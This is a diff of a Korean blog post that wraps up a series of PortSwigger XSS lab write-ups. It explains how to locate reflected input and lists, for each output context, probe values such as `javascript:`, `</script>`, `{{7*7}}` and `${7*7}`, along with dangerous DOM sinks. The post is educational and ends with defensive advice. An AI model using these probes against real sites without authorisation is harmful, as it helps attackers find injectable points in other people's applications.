+그래서 먼저 `k7xq2m9a`처럼 특수문자가 없는 짧은 문자열을 넣어 값이 나오는 위치부터 모두 찾는 편이 낫다. [PortSwigger의 진단 절차](https://portswigger.net/web-security/cross-site-scripting/reflected)도 8자 정도의 영문자와 숫자로 위치를 먼저 확인한다. 같은 값이 여러 위치에 나오기도 하는데, 앞의 [`onclick` 문제](/write-up/portswigger/xss/write-up-portswigger---stored-xss-into-onclick-event-with-angle-brackets-and-double-quotes-html-encoded-and-single-quotes-and-backslash-escaped/)에서는 Website에 입력한 값이 `href`와 `onclick` 두 곳에 들어간다.
+
+위치를 찾았으면 그 위치에서 의미가 있는 값만 넣어 본다.
+
+| 값이 나온 위치 | 넣어 볼 값 | 이렇게 되면 더 확인한다 |
+| --- | --- | --- |
+| HTML 본문 | `<b>`, `{{7*7}}` | 태그로 들어가거나 `49`로 바뀐다 |
+| 태그의 속성 값 | 값을 감싼 따옴표 | 속성 값이 닫힌다 |
+| 링크 주소 | `javascript:` | 주소 맨 앞에 그대로 남는다 |
+| 이벤트 속성 | `&#39;` | `&`가 `&amp;`로 바뀌지 않는다 |
+| `<script>` 안의 문자열 | 값을 감싼 따옴표, `\`, `</script>` | 하나라도 그대로 남는다 |
+| 템플릿 리터럴 | `${7*7}` | `49`로 바뀐다 |
+| CSP 헤더 | `;` | 그대로 남는다 |
+| 응답에는 없고 Elements에만 있음 | 값을 넣는 스크립트를 찾는다 | `innerHTML`, `document.write()`, `eval()`, `$()`로 전달된다 |
 
 ---
 
 ## 마치며
 
-이 글에서는 XSS의 정의와 동작 원리, Reflected·Stored·DOM 기반 세 유형, 공격의 영향과 진단·대응 방법을 정리했다.  
-XSS는 SQL Injection이 서버 측 데이터베이스를 노리는 것과 달리, 다른 사용자를 겨냥하는 **클라이언트 측 취약점**이라는 점이 가장 큰 특징이다.
+꺾쇠를 막았는데도 실행된 것은, 입력이 들어간 위치에서 코드를 실행하는 데 꺾쇠가 필요하지 않았기 때문이다.  
+속성과 JavaScript 문자열에서는 따옴표가, CSP 헤더에서는 세미콜론이 필요한 문자였고, 템플릿 리터럴과 AngularJS에서는 값을 닫을 필요도 없었다.
 
-세 유형 모두 "신뢰할 수 없는 입력이 코드로 해석되는" 동일한 뿌리에서 출발하지만, 스크립트가 유입되는 경로와 발생 위치가 다르기 때문에 진단·대응 접근도 달라진다.  
-특히 실제 진단에서는 취약점을 어느 위치에서 어떤 컨텍스트로 실행할 수 있는지를 정확히 파악하는 것이 페이로드 선택의 출발점이 되므로, 유형과 컨텍스트를 함께 이해해 두는 것이 도움이 된다.
+그래서 응답에서 `&lt;`를 보았을 때는, 그 문자가 이 위치에서 정말 필요한 문자였는지까지 확인해 볼 필요가 있다고 생각한다.  
+막는 쪽에서도 마찬가지다. 같은 필터를 거친 값이 `<script>` 안에서는 막히고 `onclick`에서는 실행된 것처럼, 문자를 처리하는 방법은 값을 출력할 위치에 맞춰 정해야 한다.
+
+30문제를 풀고 나서는 XSS가 발생할 수 있는 지점을 보는 시야가 넓어졌다. 평소라면 그냥 지나갔을 부분도 이제는 XSS가 될 수 있는 곳으로 보인다.
 
 ---
 
 > 참고자료  
 > https://portswigger.net/web-security/cross-site-scripting  
+> https://portswigger.net/web-security/cross-site-scripting/contexts  
 > https://portswigger.net/web-security/cross-site-scripting/reflected  
-> https://portswigger.net/web-security/cross-site-scripting/stored  
-> https://portswigger.net/web-security/cross-site-scripting/dom-based  
-> https://portswigger.net/web-security/cross-site-scripting/preventing
+> https://html.spec.whatwg.org/multipage/parsing.html#script-data-state  
+> https://docs.angularjs.org/guide/security  
+> https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Content-Security-Policy  
